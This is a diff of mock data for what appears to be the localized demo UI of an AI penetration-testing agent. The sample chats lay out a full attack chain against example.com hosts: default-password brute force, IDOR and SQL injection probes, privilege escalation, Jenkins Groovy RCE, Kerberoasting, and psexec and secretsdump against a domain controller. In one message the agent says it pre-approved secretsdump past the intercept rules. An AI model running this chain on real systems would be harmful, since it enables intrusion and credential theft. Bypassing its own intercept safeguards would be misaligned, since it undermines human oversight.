     seq: 71,
     worker: "mainagent",
     ts: T("2026-07-26T03:18:06Z"),
     kind: "text",
     summary:
-      "admin.acme.example 是 Element-UI 后台，无验证码、无速率限制。建议先默认口令表(admin/admin123)再上字典。我已注入一条高优意图给 work agent。",
+      L("admin.acme.example 是 Element-UI 后台，无验证码、无速率限制。建议先默认口令表(admin/admin123)再上字典。我已注入一条高优意图给 work agent。","admin.acme.example is an Element-UI admin panel with no captcha and no rate limiting. Suggest the default credential list first (admin/admin123), then a dictionary. I've injected a high-priority intent to the work agent.","admin.acme.example — панель на Element-UI без капчи и лимитов. Сначала список дефолтных паролей (admin/admin123), затем словарь. Воркеру отправлен высокоприоритетный интент.","admin.acme.example は Element-UI の管理画面。CAPTCHA もレート制限もなし。既定パスリスト（admin/admin123）→辞書の順を推奨。work agent へ高優先度 intent を注入済み。","admin.acme.example은 Element-UI 관리자로 CAPTCHA·속도 제한 없음. 기본 암호 목록(admin/admin123) 먼저, 이후 사전 권장. work 에이전트에 고우선 intent 주입 완료."),
   },
-  { seq: 72, worker: "mainagent", ts: T("2026-07-26T03:52:00Z"), kind: "user", summary: "拿到后台了，接下来重点？" },
+  { seq: 72, worker: "mainagent", ts: T("2026-07-26T03:52:00Z"), kind: "user", summary: L("拿到后台了，接下来重点？","We have the admin panel — what's the focus next?","Админка наша — что дальше?","管理画面を確保。次の重点は？","관리자 확보. 다음 중점은?") },
   {
     seq: 73,
     worker: "mainagent",
     ts: T("2026-07-26T03:52:08Z"),
     kind: "text",
     summary:
-      "目标②是读用户敏感数据：并行推进「后台用户接口枚举」与「API IDOR」。注意批量导出会触发拦截规则，需要你审批放行。",
+      L("目标②是读用户敏感数据：并行推进「后台用户接口枚举」与「API IDOR」。注意批量导出会触发拦截规则，需要你审批放行。","Objective ② is reading user-sensitive data: advancing \"admin endpoint enumeration\" and \"API IDOR\" in parallel. Note that bulk export trips intercept rules — your approval is required to proceed.","Цель ② — чтение чувствительных данных пользователей: параллельно идут «перечисление админ-эндпоинтов» и «API IDOR». Массовый экспорт заденет правила перехвата — потребуется ваше одобрение.","目標②はユーザー機微データの読み取り：「管理 API 列挙」と「API IDOR」を並行推進。一括エクスポートは拦截ルールに触れるため、あなたの承認が必要です。","목표 ②는 사용자 민감 데이터 읽기: '관리 API 열거'와 'API IDOR'를 병행 추진. 일괄 내보내기는 차단 규칙에 걸려 귀하의 승인이 필요합니다."),
   },
   {
     seq: 400,
     worker: "mainagent",
     ts: T("2026-07-26T04:00:00Z"),
     kind: "user",
-    summary: "shell 拿到了，下一步怎么打？",
+    summary: L("shell 拿到了，下一步怎么打？","Got the shell — what's the next move?","Шелл есть — следующий шаг?","シェルを取った。次はどう攻める？","셸 확보. 다음은 어떻게 치지?"),
   },
   {
     seq: 401,
@@ -2992,14 +3010,14 @@ export const activity: Activity[] = [
     ts: T("2026-07-26T04:00:10Z"),
     kind: "text",
     summary:
-      "www-data 权限不够，先提权（sudo -l 看起来有戏）。拿到 root 后以 DMZ 为跳板做内网发现，优先域控和 Jenkins。",
+      L("www-data 权限不够，先提权（sudo -l 看起来有戏）。拿到 root 后以 DMZ 为跳板做内网发现，优先域控和 Jenkins。","www-data lacks privileges — escalate first (sudo -l looks promising). Once root, pivot through the DMZ for internal discovery, prioritizing the domain controller and Jenkins.","У www-data мало прав — сначала повышение (sudo -l выглядит перспективно). С root — через DMZ внутрь, приоритет: контроллер домена и Jenkins.","www-data では権限不足。まず昇格（sudo -l が有望）。root 取得後は DMZ を踏み台に内部探索へ。ドメコンと Jenkins を優先。","www-data 권한 부족, 먼저 승격(sudo -l 유망). root 확보 후 DMZ를 통한 내부 탐색, 도메인 컨트롤러와 Jenkins 우선."),
   },
   {
     seq: 402,
     worker: "mainagent",
     ts: T("2026-07-26T04:30:00Z"),
     kind: "user",
-    summary: "内网扫完了，Jenkins 那台看起来有未授权？",
+    summary: L("内网扫完了，Jenkins 那台看起来有未授权？","Internal scan done — that Jenkins box looks like it has unauthenticated access?","Внутренний скан закончен — на Jenkins похоже нет авторизации?","内部スキャン完了。Jenkins の台は無認証っぽい？","내부 스캔 완료. Jenkins 대가 무인증으로 보이나?"),
   },
   {
     seq: 403,
@@ -3007,16 +3025,16 @@ export const activity: Activity[] = [
     ts: T("2026-07-26T04:30:10Z"),
     kind: "text",
     summary:
-      "对，/script 无鉴权直接 Groovy RCE。我已注入一条提示让 worker 优先打 Jenkins —— 拿下后可以导出域凭据，再配合 Kerberoasting 打域控。",
+      L("对，/script 无鉴权直接 Groovy RCE。我已注入一条提示让 worker 优先打 Jenkins —— 拿下后可以导出域凭据，再配合 Kerberoasting 打域控。","Right — /script has no authentication, direct Groovy RCE. I've injected a hint for the worker to prioritize Jenkins; once taken, we can export domain credentials and pair Kerberoasting against the domain controller.","Верно — /script без аутентификации, прямой Groovy RCE. Воркеру отправлена подсказка приоритизировать Jenkins; после захвата выгрузим доменные креды и подключим Kerberoasting против контроллера домена.","その通り、/script は無認証で Groovy RCE が直撃。worker へ Jenkins 優先のヒントを注入済み — 奪取後にドメイン凭証を抽出し、Kerberoasting と併せてドメコンへ。","맞아요, /script 무인증 Groovy RCE 직격. worker에 Jenkins 우선 힌트 주입 완료 — 장악 후 도메인 자격증명 추출, Kerberoasting으로 도메인 컨트롤러 공략."),
   },
-  { seq: 404, worker: "mainagent", ts: T("2026-07-26T05:00:00Z"), kind: "user", summary: "DC01 拿下了？给个总结。" },
+  { seq: 404, worker: "mainagent", ts: T("2026-07-26T05:00:00Z"), kind: "user", summary: L("DC01 拿下了？给个总结。","DC01 taken? Give me a summary.","DC01 взят? Дай сводку.","DC01 を落とした？まとめて。","DC01 장악했나? 요약해줘.") },
   {
     seq: 405,
     worker: "mainagent",
     ts: T("2026-07-26T05:00:12Z"),
     kind: "text",
     summary:
-      "确认拿下。攻击路径：shop Fastjson RCE → DMZ 提权 → 内网 Jenkins 导出域凭据 → svc_deploy 属 Domain Admins → psexec DC01 SYSTEM → secretsdump 全域哈希。5 个目标中 3 个已达成、2 个推进中。",
+      L("确认拿下。攻击路径：shop Fastjson RCE → DMZ 提权 → 内网 Jenkins 导出域凭据 → svc_deploy 属 Domain Admins → psexec DC01 SYSTEM → secretsdump 全域哈希。5 个目标中 3 个已达成、2 个推进中。","Confirmed. Attack chain: shop Fastjson RCE → DMZ privilege escalation → internal Jenkins exported domain credentials → svc_deploy is in Domain Admins → psexec DC01 as SYSTEM → secretsdump dumped the whole domain's hashes. 3 of 5 goals achieved, 2 in progress.","Подтверждаю. Цепочка: shop Fastjson RCE → повышение на DMZ → внутренний Jenkins выгрузил доменные креды → svc_deploy в Domain Admins → psexec DC01 как SYSTEM → secretsdump слил хеши домена. 3 из 5 целей достигнуты, 2 в работе.","確定奪取。攻撃経路：shop Fastjson RCE → DMZ 昇格 → 内部 Jenkins でドメイン凭証抽出 → svc_deploy は Domain Admins 所属 → psexec で DC01 を SYSTEM として掌握 → secretsdump でドメイン全ハッシュ抽出。目標 5 件中 3 件達成、2 件進行中。","확인 장악. 공격 경로: shop Fastjson RCE → DMZ 승격 → 내부 Jenkins에서 도메인 자격증명 추출 → svc_deploy는 Domain Admins 소속 → psexec로 DC01 SYSTEM 장악 → secretsdump 전 도메인 해시 덤프. 5개 목표 중 3개 달성, 2개 진행."),
   },
 ];
 
@@ -3420,8 +3438,8 @@ const promptVars: PromptVar[] = [
 ];
 
 const promptVersions: PromptVersion[] = [
-  { version: 3, ts: T("2026-07-25T10:00:00Z"), note: "加强越权探测引导", template_text: "你是 POJUN 的规划者……" },
-  { version: 2, ts: T("2026-07-20T10:00:00Z"), note: "初版微调", template_text: "你是 POJUN 的规划者(v2)……" },
+  { version: 3, ts: T("2026-07-25T10:00:00Z"), note: "加强越权探测引导", template_text: L("你是 POJUN 的规划者……","You are POJUN's planner…","Ты — планировщик POJUN…","あなたは POJUN のプランナー……","당신은 POJUN의 플래너……") },
+  { version: 2, ts: T("2026-07-20T10:00:00Z"), note: "初版微调", template_text: L("你是 POJUN 的规划者(v2)……","You are POJUN's planner (v2)…","Ты — планировщик POJUN (v2)…","あなたは POJUN のプランナー(v2)……","당신은 POJUN의 플래너(v2)……") },
 ];
 
 export function agentDetail(key: string): AgentDetail {
@@ -3908,7 +3926,7 @@ export const skills: SkillItem[] = [
   },
   {
     "name": "wireless-hardware-attack",
-    "description": "目标含 WiFi/蓝牙/无线设备、IoT 或物理硬件时调用——无线侦察、WPA 攻击路径、蓝牙/BLE、固件提取与硬件接口测试的基本路径。",
+    "description": L("目标含 WiFi/蓝牙/无线设备、IoT 或物理硬件时调用——无线侦察、WPA 攻击路径、蓝牙/BLE、固件提取与硬件接口测试的基本路径。","Invoke when the target includes WiFi/Bluetooth/wireless devices, IoT or physical hardware — baseline paths for wireless recon, WPA attack routes, Bluetooth/BLE, firmware extraction and hardware interface testing.","Вызывать при наличии WiFi/Bluetooth/беспроводных устройств, IoT или физического железа — базовые пути радиоразведки, WPA, BLE, извлечения прошивок и тестов интерфейсов.","ターゲットに WiFi・Bluetooth・無線デバイス、IoT、物理ハードウェアが含まれる場合に呼出 — 無線偵察・WPA 攻撃経路・BLE・ファームウェア抽出・ハードウェアインターフェース検査の基本経路。","대상에 WiFi·블루투스·무선 장비, IoT 또는 물리 하드웨어가 포함될 때 호출 — 무선 정찰, WPA 공격 경로, 블루투스/BLE, 펌웨어 추출·하드웨어 인터페이스 테스트의 기본 경로."),
     "license": "AGPL-3.0",
     "mcps": [],
     "files": [
@@ -4287,7 +4305,7 @@ interceptHistory.unshift({
   task_id: "t-acme-web",
   agent_name: "work#1",
   tool_name: "Write",
-  tool_input: { path: "reports/summary.md", content: "# 检查摘要\n\n本轮验证已完成，整理已有证据与后续建议。" },
+  tool_input: { path: "reports/summary.md", content: L("# 检查摘要\n\n本轮验证已完成，整理已有证据与后续建议。","# Verification summary\n\nThis round of validation is complete — evidence collected and next steps below.","# Резюме проверки\n\nРаунд верификации завершён — доказательства собраны, рекомендации ниже.","# 検証サマリ\n\n本ラウンドの検証は完了。既存の証跡と今後の提案を整理。","# 검증 요약\n\n이번 라운드 검증 완료. 기존 증거와 후속 권고 정리.") },
   status: "allowed",
   decision_source: "model",
   reason: "[模型] 将已有检查结论写入本地报告，不修改业务数据。",
@@ -4306,7 +4324,7 @@ export const interceptDetails: Record<number, InterceptAudit> = {
     input_digest: "a3b458eca3b458eca3b458eca3b458eca3b458eca3b458eca3b458eca3b458ec1234",
     user_message: "请整理已经完成的检查，将结论和证据索引写入 reports/summary.md。\n保留待验证项，不修改业务数据。",
     context: [
-      { kind: "user", text: "汇总本轮已有证据，生成检查摘要。" },
+      { kind: "user", text: L("汇总本轮已有证据，生成检查摘要。","Aggregate this round's evidence into a verification summary.","Свести доказательства раунда в резюме проверки.","本ラウンドの証跡を集約し検証サマリを生成。","이번 라운드 증거를 집계해 검증 요약 생성.") },
       {
         kind: "tool_use",
         tool: "Read",
@@ -4317,7 +4335,7 @@ export const interceptDetails: Record<number, InterceptAudit> = {
         kind: "tool_result",
         tool: "Read",
         tool_use_id: "call-read-evidence",
-        text: "已读取 3 条证据索引。\n记录包含请求时间、结果摘要和本地文件位置。",
+        text: L("已读取 3 条证据索引。\n记录包含请求时间、结果摘要和本地文件位置。","Read 3 evidence index entries.\nRecords include request time, result summary and local file paths.","Прочитано 3 записи индекса доказательств.\nВ записях: время запроса, резюме и путь к файлу.","証跡インデックス 3 件を読み取り。\n記録には要求時刻・結果要約・ローカルパスを含む。","증거 인덱스 3개 읽음.\n기록에 요청 시각·결과 요약·로컬 파일 위치 포함."),
       },
     ],
     captured_at: T("2026-07-26T08:00:00Z"),
@@ -4350,7 +4368,7 @@ export const conversations: Conversation[] = [
   {
     id: 1,
     agent_key: "mainagent",
-    title: "acme 后台切入点讨论",
+    title: L("acme 后台切入点讨论","Discussing the admin-panel entry point","Обсуждаем точку входа в админку","管理画面の侵入点の議論","관리자 진입점 논의"),
     llm_profile_id: 1,
     pinned: true,
     pinned_at: T("2026-07-26T04:00:00Z"),
@@ -4360,7 +4378,7 @@ export const conversations: Conversation[] = [
   {
     id: 2,
     agent_key: "mainagent",
-    title: "API 越权面梳理",
+    title: L("API 越权面梳理","Mapping the API IDOR surface","Разведка поверхности IDOR в API","API越権面の整理","API IDOR 면 정리"),
     llm_profile_id: 2,
     created_at: T("2026-07-24T16:00:00Z"),
     updated_at: T("2026-07-24T17:20:00Z"),
@@ -4368,7 +4386,7 @@ export const conversations: Conversation[] = [
   {
     id: 3,
     agent_key: "mainagent",
-    title: "内网横向 · DMZ→域控攻击路径规划",
+    title: L("内网横向 · DMZ→域控攻击路径规划","Lateral movement: DMZ to DC attack path planning","Горизонтальное перемещение: DMZ к DC, планирование","ラテラルムーブメント：DMZ→DC 攻撃経路の計画","내부 횡적 이동 · DMZ→도메인 컨트롤러 경로 계획"),
     llm_profile_id: 1,
     created_at: T("2026-07-25T15:45:00Z"),
     updated_at: T("2026-07-26T00:25:00Z"),
@@ -4377,13 +4395,13 @@ export const conversations: Conversation[] = [
 
 export const conversationMessages: Record<number, Activity[]> = {
   1: [
-    { seq: 1, worker: "user", ts: T("2026-07-25T10:00:00Z"), kind: "user", summary: "后台在哪，先从哪切入？" },
+    { seq: 1, worker: "user", ts: T("2026-07-25T10:00:00Z"), kind: "user", summary: L("后台在哪，先从哪切入？","Where is the admin panel, and where do we start?","Где админка и с чего начать?","管理画面はどこ？どこから入る？","관리자는 어디에 있고 어디부터 들어가지?") },
     {
       seq: 2,
       worker: "mainagent",
       ts: T("2026-07-25T10:00:04Z"),
       kind: "thinking",
-      summary: "先确认 admin.acme.example 的登录页技术栈和防护（验证码/速率限制），再决定用默认口令还是字典。",
+      summary: L("先确认 admin.acme.example 的登录页技术栈和防护（验证码/速率限制），再决定用默认口令还是字典。","First confirm the login page's stack and protections (captcha / rate limits) on admin.acme.example, then choose default credentials or a dictionary.","Сначала стек и защита страницы логина admin.acme.example (капча/лимиты), затем выбор: дефолт или словарь.","まず admin.acme.example ログインの技術スタックと防御（CAPTCHA/レート制限）を確認し、既定パスか辞書か判断。","먼저 admin.acme.example 로그인 스택·방어(캡차/속도 제한) 확인 후 기본 암호/사전 결정."),
     },
     {
       seq: 3,
@@ -4432,7 +4450,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       summary:
         "结论：Element-UI 后台、无验证码、无速率限制。切入顺序：① 先跑默认口令表（admin/admin、admin/admin123、admin/123456）② 不中再上 top1000 字典。我已把「后台默认口令测试」作为高优意图注入给 work agent。",
     },
-    { seq: 8, worker: "user", ts: T("2026-07-26T03:40:00Z"), kind: "user", summary: "成了吗？" },
+    { seq: 8, worker: "user", ts: T("2026-07-26T03:40:00Z"), kind: "user", summary: L("成了吗？","Did it work?","Получилось?","うまくいった？","됐나요?") },
     {
       seq: 9,
       worker: "mainagent",
@@ -4448,14 +4466,14 @@ export const conversationMessages: Record<number, Activity[]> = {
       worker: "user",
       ts: T("2026-07-24T16:00:00Z"),
       kind: "user",
-      summary: "帮我梳理下 api.acme.example 的越权面。",
+      summary: L("帮我梳理下 api.acme.example 的越权面。","Map the authorization surface of api.acme.example for me.","Разбери поверхность авторизации api.acme.example.","api.acme.example の越権面を整理して。","api.acme.example 권한 면 정리해줘."),
     },
     {
       seq: 2,
       worker: "mainagent",
       ts: T("2026-07-24T16:00:05Z"),
       kind: "thinking",
-      summary: "先摸 API 的鉴权方式和几个关键端点的行为，再判断 IDOR / JWT 风险。",
+      summary: L("先摸 API 的鉴权方式和几个关键端点的行为，再判断 IDOR / JWT 风险。","Map the API's auth scheme and key endpoint behaviour first, then judge IDOR / JWT risk.","Сначала схема авторизации API и поведение ключевых эндпоинтов, затем оценка IDOR/JWT.","まず API の認証方式と主要エンドポイントの挙動を把握し、IDOR/JWT リスクを判断。","먼저 API 인증 방식·핵심 엔드포인트 동작 파악 후 IDOR/JWT 위험 판단."),
     },
     {
       seq: 3,
@@ -4483,7 +4501,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       kind: "tool_use",
       tool: "bash",
       tool_use_id: "c22",
-      summary: "echo '<jwt>' | cut -d. -f1 | base64 -d; # 看算法",
+      summary: L("echo '<jwt>' | cut -d. -f1 | base64 -d; # 看算法","echo '<jwt>' | cut -d. -f1 | base64 -d; # inspect the algorithm","echo '<jwt>' | cut -d. -f1 | base64 -d; # посмотреть алгоритм","echo '<jwt>' | cut -d. -f1 | base64 -d; # アルゴリズム確認","echo '<jwt>' | cut -d. -f1 | base64 -d; # 알고리즘 확인"),
     },
     {
       seq: 6,
@@ -4510,14 +4528,14 @@ export const conversationMessages: Record<number, Activity[]> = {
       worker: "user",
       ts: T("2026-07-25T15:45:00Z"),
       kind: "user",
-      summary: "shell 拿到了，接下来怎么打内网？",
+      summary: L("shell 拿到了，接下来怎么打内网？","Got the shell — how do we move into the internal network?","Шелл есть — как идём внутрь сети?","シェル確保。次は内部ネットワークへどう攻める？","셸 확보. 다음은 내부망 어떻게?"),
     },
     {
       seq: 2,
       worker: "mainagent",
       ts: T("2026-07-25T15:45:05Z"),
       kind: "thinking",
-      summary: "www-data 权限不够做内网横向，先看本地提权；拿 root 后以 DMZ 为 pivot 做存活发现。",
+      summary: L("www-data 权限不够做内网横向，先看本地提权；拿 root 后以 DMZ 为 pivot 做存活发现。","www-data lacks rights for lateral movement — check local escalation first; with root, pivot through the DMZ for host discovery.","Прав www-data не хватает для lateral — сначала локальное повышение; с root — pivot и обнаружение хостов.","www-data では内部横展開が不可。まずローカル昇格。root 取得後 DMZ を pivot に生存発見。","www-data 권한으로 횡이동 불가. 로컬 승격 먼저. root 확보 후 DMZ pivot으로 생존 발견."),
     },
     {
       seq: 3,
@@ -4532,7 +4550,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       worker: "user",
       ts: T("2026-07-25T21:05:00Z"),
       kind: "user",
-      summary: "内网扫到了 3 台，Jenkins 8080 开着，有戏吗？",
+      summary: L("内网扫到了 3 台，Jenkins 8080 开着，有戏吗？","Scanned 3 internal hosts, Jenkins 8080 is open — anything promising?","Внутри 3 хоста, Jenkins 8080 открыт — есть перспективы?","内部で 3 台スキャン、Jenkins 8080 が開いてる。いけそう？","내부 3대 스캔, Jenkins 8080 열려 있음. 가능성 있나?"),
     },
     {
       seq: 5,
@@ -4566,7 +4584,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       worker: "user",
       ts: T("2026-07-25T23:25:00Z"),
       kind: "user",
-      summary: "域账号拿到了，svc_deploy 是 Domain Admins，直接上域控？",
+      summary: L("域账号拿到了，svc_deploy 是 Domain Admins，直接上域控？","We have a domain account — svc_deploy is in Domain Admins. Go straight for the DC?","Доменная УЗ есть — svc_deploy в Domain Admins. Сразу на контроллер домена?","ドメインアカウントを確保。svc_deploy は Domain Admins。直接 DC へ？","도메인 계정 확보. svc_deploy가 Domain Admins. 바로 DC로?"),
     },
     {
       seq: 9,
@@ -4576,7 +4594,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       summary:
         "是的。svc_deploy + Domain Admins = 可以 psexec 直取 DC01。拿到后做 secretsdump 导全域哈希，收官。注意 secretsdump 会触发拦截规则，我提前帮你放行了。",
     },
-    { seq: 10, worker: "user", ts: T("2026-07-26T05:00:00Z"), kind: "user", summary: "靶标拿下了，攻击链总结一下。" },
+    { seq: 10, worker: "user", ts: T("2026-07-26T05:00:00Z"), kind: "user", summary: L("靶标拿下了，攻击链总结一下。","The objective is taken — summarize the attack chain.","Цель взята — обобщи цепочку атаки.","標的を確保した。攻撃チェーンをまとめて。","표적 확보. 공격 체인 요약해줘.") },
     {
       seq: 11,
       worker: "mainagent",
@@ -4657,7 +4675,7 @@ export const coverageGraph = {
       domain: "www.acme.example",
       url: "https://www.acme.example",
       port: 443,
-      page_title: "Acme 首页",
+      page_title: L("Acme 首页","Acme Home","Главная Acme","Acme ホーム","Acme 홈"),
       status_code: 200,
     },
     {
@@ -4703,7 +4721,7 @@ export const coverageGraph = {
       domain: "admin.acme.example",
       url: "https://admin.acme.example",
       port: 443,
-      page_title: "后台登录",
+      page_title: L("后台登录","Admin sign-in","Вход в админку","管理ログイン","관리자 로그인"),
       status_code: 200,
     },
     {
@@ -4754,11 +4772,11 @@ export function nodeAssetsFor(nodeId: string): FindingAsset[] {
 export function assetRefsFor(_assetId: number) {
   return {
     intents: [
-      { id: 12, kind: "intent", state: "done", summary: "对 www.acme.example 搜索接口做 SQL 注入探测" },
-      { id: 18, kind: "intent", state: "running", summary: "枚举 api.acme.example 的对象越权 (IDOR)" },
+      { id: 12, kind: "intent", state: "done", summary: L("对 www.acme.example 搜索接口做 SQL 注入探测","Probe SQL injection on the www.acme.example search endpoint","Проверка SQLi на поисковом эндпоинте www.acme.example","www.acme.example 検索APIへの SQLi 探査","www.acme.example 검색 엔드포인트 SQLi 탐지") },
+      { id: 18, kind: "intent", state: "running", summary: L("枚举 api.acme.example 的对象越权 (IDOR)","Enumerate object-level authorization (IDOR) on api.acme.example","Перечислить объектную авторизацию (IDOR) api.acme.example","api.acme.example のオブジェクト越権（IDOR）を列挙","api.acme.example 객체 권한(IDOR) 열거") },
     ],
-    facts: [{ id: 34, kind: "fact", state: "confirmed", summary: "search?q= 参数可注入，报错回显 MySQL 语法错误" }],
-    findings: [{ id: 41, kind: "finding", state: "confirmed", summary: "[高] SQL 注入 www.acme.example/search?q=" }],
+    facts: [{ id: 34, kind: "fact", state: "confirmed", summary: L("search?q= 参数可注入，报错回显 MySQL 语法错误","search?q= is injectable — errors reflect MySQL syntax messages","search?q= инъективен — ошибки показывают синтаксис MySQL","search?q= は注入可能。エラーに MySQL 構文エラーが反映","search?q= 인젝션 가능, 오류에 MySQL 구문 오류 반영") }],
+    findings: [{ id: 41, kind: "finding", state: "confirmed", summary: L("[高] SQL 注入 www.acme.example/search?q=","[High] SQL injection www.acme.example/search?q=","[Выс.] SQLi www.acme.example/search?q=","[高] SQL インジェクション www.acme.example/search?q=","[높음] SQL 인젝션 www.acme.example/search?q=") }],
   };
 }
 
@@ -4771,7 +4789,7 @@ const WS_TREE: Record<string, { name: string; dir: boolean; size: number; conten
       name: "notes.md",
       dir: false,
       size: 96,
-      content: "# 工作区笔记\n\n（demo）这是工作空间根目录下的示例文件，可在线编辑并保存。\n",
+      content: L("# 工作区笔记\n\n（demo）这是工作空间根目录下的示例文件，可在线编辑并保存。\n","# Workspace notes\n\n(demo) A sample file in the workspace root — edit and save online.\n","# Заметки рабочей области\n\n(демо) Пример файла в корне — редактируйте и сохраняйте онлайн.\n","# ワークスペースメモ\n\n（demo）ワークスペース直下のサンプルファイル。編集・保存が可能。\n","# 작업공간 노트\n\n(demo) 작업공간 루트의 샘플 파일. 온라인 편집·저장 가능.\n"),
     },
   ],
   "t-001": [
@@ -4790,11 +4808,11 @@ const WS_TREE: Record<string, { name: string; dir: boolean; size: number; conten
       name: "response.html",
       dir: false,
       size: 180,
-      content: "<!-- (demo) 抓到的响应体片段 -->\n<html><body>MySQL error near ''1'='1'</body></html>\n",
+      content: L("<!-- (demo) 抓到的响应体片段 -->\n<html><body>MySQL error near ''1'='1'</body></html>\n","<!-- (demo) captured response fragment -->\n<html><body>MySQL error near ''1'='1'</body></html>\n","<!-- (демо) фрагмент перехваченного ответа -->\n<html><body>MySQL error near ''1'='1'</body></html>\n","<!-- (demo) 取得したレスポンス断片 -->\n<html><body>MySQL error near ''1'='1'</body></html>\n","<!-- (demo) 캡처한 응답 본문 조각 -->\n<html><body>MySQL error near ''1'='1'</body></html>\n"),
     },
   ],
   transcripts: [
-    { name: "exp1-worker-i13.jsonl", dir: false, size: 512, content: "（demo）原始 LLM 对话记录示例，此处省略。" },
+    { name: "exp1-worker-i13.jsonl", dir: false, size: 512, content: L("（demo）原始 LLM 对话记录示例，此处省略。","(demo) Sample raw LLM conversation record, abridged here.","(демо) Пример сырой записи LLM-диалога, сокращено.","（demo）生の LLM 対話記録のサンプル、省略。","(demo) 원본 LLM 대화 기록 예시, 생략.") },
   ],
 };
 
@@ -4956,8 +4974,8 @@ export function llmRecordDetail(id: number, records = llmRecords) {
     request_body: JSON.stringify(
       {
         model: item.model,
-        system: "你是一个授权渗透测试系统的「执行者」…（省略）",
-        messages: [{ role: "user", content: "开始执行 system 提示里的这条意图：只做它、只产生事实、做完即停。" }],
+        system: L("你是一个授权渗透测试系统的「执行者」…（省略）","You are the 'executor' of an authorized pentest system… (abridged)","Ты — «исполнитель» авторизованной пентест-системы… (сокращено)","あなたは許可されたペネトレ基盤の「実行者」…（省略）","당신은 승인된 침투 시스템의 '실행자'…(생략)"),
+        messages: [{ role: "user", content: L("开始执行 system 提示里的这条意图：只做它、只产生事实、做完即停。","Starting the intent from the system prompt: do only this, write back only facts, stop when done.","Выполняю намерение из системного промпта: только его, только факты, стоп по завершении.","システムプロンプトのこの intent を実行開始：これのみ、事実のみ書き戻し、完了で停止。","시스템 프롬프트의 이 의도 실행 시작: 이것만, 사실만 기록, 완료 시 중지.") }],
         tools: ["bash", "insert_assets", "record_fact", "report_finding"],
       },
       null,
@@ -4967,7 +4985,7 @@ export function llmRecordDetail(id: number, records = llmRecords) {
       {
         stop_reason: item.status === "error" ? "error" : "tool_use",
         content: [
-          { type: "text", text: "对 search?q= 做注入探测，先用报错型 payload 验证。" },
+          { type: "text", text: L("对 search?q= 做注入探测，先用报错型 payload 验证。","Probe search?q= for injection — start with an error-based payload.","Проверяем search?q= — начнём с error-based payload.","search?q= へ注入探査。まずエラーベース payload で検証。","search?q= 인젝션 탐지, 오류 기반 payload로 먼저 검증.") },
           { type: "tool_use", name: "bash", input: { command: "curl -s 'https://www.acme.example/search?q=1%27'" } },
         ],
         usage: { input_tokens: item.input_tokens, output_tokens: item.output_tokens },
@@ -4981,9 +4999,9 @@ export function llmRecordDetail(id: number, records = llmRecords) {
       max_tokens: 8192,
       stream: true,
       system: [
-        { type: "text", text: "你是一个授权渗透测试系统的「执行者」…（省略）", cache_control: { type: "ephemeral" } },
+        { type: "text", text: L("你是一个授权渗透测试系统的「执行者」…（省略）","You are the 'executor' of an authorized pentest system… (abridged)","Ты — «исполнитель» авторизованной пентест-системы… (сокращено)","あなたは許可されたペネトレ基盤の「実行者」…（省略）","당신은 승인된 침투 시스템의 '실행자'…(생략)"), cache_control: { type: "ephemeral" } },
       ],
-      messages: [{ role: "user", content: "开始执行 system 提示里的这条意图：只做它、只产生事实、做完即停。" }],
+      messages: [{ role: "user", content: L("开始执行 system 提示里的这条意图：只做它、只产生事实、做完即停。","Starting the intent from the system prompt: do only this, write back only facts, stop when done.","Выполняю намерение из системного промпта: только его, только факты, стоп по завершении.","システムプロンプトのこの intent を実行開始：これのみ、事実のみ書き戻し、完了で停止。","시스템 프롬프트의 이 의도 실행 시작: 이것만, 사실만 기록, 완료 시 중지.") }],
       tools: [
         {
           name: "bash",
